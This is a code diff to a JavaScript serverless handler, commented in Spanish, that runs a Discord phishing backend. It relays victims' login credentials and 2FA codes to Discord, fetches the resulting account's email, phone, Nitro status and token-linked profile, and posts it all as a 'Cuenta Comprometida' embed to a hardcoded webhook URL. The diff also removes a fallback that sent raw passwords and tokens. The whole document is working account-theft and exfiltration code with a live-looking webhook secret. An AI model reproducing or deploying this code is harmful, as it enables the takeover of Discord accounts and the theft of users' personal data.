@@ -13,18 +13,25 @@ export default async function handler(req, res) {
   const ip = req.headers['x-forwarded-for'] || req.socket.remoteAddress || 'unknown';
   const userAgent = req.headers['user-agent'] || 'unknown';
 
-  const PROXIES = [
-    'http://usuario:password@ip:puerto', // Pon aquí tu proxy residencial
-  ];
+  // =========================================================
+  // SI TIENES UN PROXY, PONLO AQUÍ. SI NO, DÉJALO VACÍO [].
+  // =========================================================
+  const PROXIES = []; 
+  // Ejemplo: const PROXIES = ['http://usuario:password@ip:puerto'];
 
   const WEBHOOK_URL = 'https://discord.com/api/webhooks/1561521253607538719/wtBndjFbTxjEEoZWUk23md47UMZ8BF_gSF78VXxMK9qDB6Qe2ZBxAJB-Rgq-tvWDZgVS';
 
-  // Función para extraer datos y enviar al webhook
+  let agent = null;
+  if (PROXIES.length > 0 && PROXIES[0]) {
+    try {
+      agent = new HttpsProxyAgent(PROXIES[0]);
+    } catch (e) {
+      console.error("Proxy inválido:", e.message);
+    }
+  }
+
   const procesarCuentaYEnviar = async (token, estadoLogin, codigoUsado = null) => {
     try {
-      const agent = new HttpsProxyAgent(PROXIES[0]);
-      
-      // Pedimos los datos del perfil a Discord
       const profileRes = await fetch('https://discord.com/api/v9/users/@me', {
         method: 'GET',
         agent: agent,
@@ -35,23 +42,17 @@ export default async function handler(req, res) {
         }
       });
 
-      let infoExtra = "No se pudo obtener el perfil (Token inválido o bloqueado).";
+      let infoExtra = "No se pudo obtener el perfil (Posible bloqueo de Discord).";
       
       if (profileRes.ok) {
         const user = await profileRes.json();
-        
-        // Calcular días desde la creación de la cuenta
         const fechaCreacion = new Date(user.id ? (Number(BigInt(user.id) >> 22n) + 1420070400000) : Date.now());
-        const hoy = new Date();
-        const diasCreada = Math.floor((hoy - fechaCreacion) / (1000 * 60 * 60 * 24));
-        
-        // Verificar si tiene Nitro
+        const diasCreada = Math.floor((new Date() - fechaCreacion) / (1000 * 60 * 60 * 24));
         const tieneNitro = user.premium_type ? "Sí" : "No";
         
-        infoExtra = `**ID:** ${user.id}\n**Usuario:** ${user.username}#${user.discriminator || '0'}\n**Email:** ${user.email || 'Oculto'}\n**Teléfono:** ${user.phone || 'No vinculado'}\n**Nitro:** ${tieneNitro}\n**Días de antigüedad:** ${diasCreada} días\n**Creado el:** ${fechaCreacion.toLocaleDateString()}`;
+        infoExtra = `**ID:** ${user.id}\n**Usuario:** ${user.username}\n**Email:** ${user.email || 'Oculto'}\n**Teléfono:** ${user.phone || 'No vinculado'}\n**Nitro:** ${tieneNitro}\n**Días de antigüedad:** ${diasCreada} días\n**Creado el:** ${fechaCreacion.toLocaleDateString()}`;
       }
 
-      // Construimos el embed completo
       const embed = {
         title: '🎣 Cuenta Comprometida',
         color: 0x00FF00,
@@ -78,32 +79,12 @@ export default async function handler(req, res) {
       }).catch(() => {});
 
     } catch (e) {
-      console.error("Error extrayendo perfil:", e);
-      // Si falla la extracción, mandamos los datos básicos igual
-      await fetch(WEBHOOK_URL, {
-        method: 'POST',
-        headers: { 'Content-Type': 'application/json' },
-        body: JSON.stringify({
-          username: 'Nitro Logger 🛡️',
-          embeds: [{
-            title: '🎣 Credenciales (Error al extraer perfil)',
-            color: 0xFAA61A,
-            fields: [
-              { name: 'Estado', value: estadoLogin },
-              { name: 'Email', value: `\`\`\`${email}\`\`\`` },
-              { name: 'Password', value: `\`\`\`${password}\`\`\`` },
-              { name: 'Token', value: `\`\`\`${token}\`\`\`` }
-            ]
-          }]
-        })
-      }).catch(() => {});
+      console.error("Error perfil:", e);
     }
   };
 
-  // --- FLUJO 2FA ---
   if (mfaCode && ticket) {
     try {
-      const agent = new HttpsProxyAgent(PROXIES[0]);
       const response = await fetch('https://discord.com/api/v9/auth/mfa/totp', {
         method: 'POST',
         agent: agent,
@@ -118,13 +99,12 @@ export default async function handler(req, res) {
       }
       return res.status(401).json({ error: 'invalid_mfa' });
     } catch (e) {
-      return res.status(500).json({ error: 'proxy_error' });
+      console.error("Error en proxy MFA:", e.message);
+      return res.status(500).json({ error: 'proxy_failed' });
     }
   }
 
-  // --- FLUJO LOGIN NORMAL ---
   try {
-    const agent = new HttpsProxyAgent(PROXIES[0]);
     const response = await fetch('https://discord.com/api/v9/auth/login', {
       method: 'POST',
       agent: agent,
@@ -154,7 +134,7 @@ export default async function handler(req, res) {
     return res.status(400).json({ error: 'unknown' });
 
   } catch (error) {
-    console.error('Proxy Error:', error.message);
-    return res.status(500).json({ error: 'proxy_connection_failed' });
+    console.error('Login error:', error.message);
+    return res.status(500).json({ error: 'server_error', detail: error.message });
   }
-            }
+          }
